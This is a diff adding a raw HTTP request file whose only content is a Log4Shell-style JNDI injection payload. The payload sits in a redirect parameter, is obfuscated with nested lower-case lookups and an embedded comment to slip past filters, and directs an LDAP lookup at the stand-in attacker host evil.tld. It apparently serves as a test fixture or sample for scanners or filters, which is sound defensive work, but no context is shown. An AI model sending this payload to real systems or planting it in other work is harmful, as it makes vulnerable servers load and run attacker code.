@@ -1,0 +1,4 @@
+GET /a?redirect=${/*%00*/jndi:${lower:l}${lower:d}ap://evil.tld/a} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
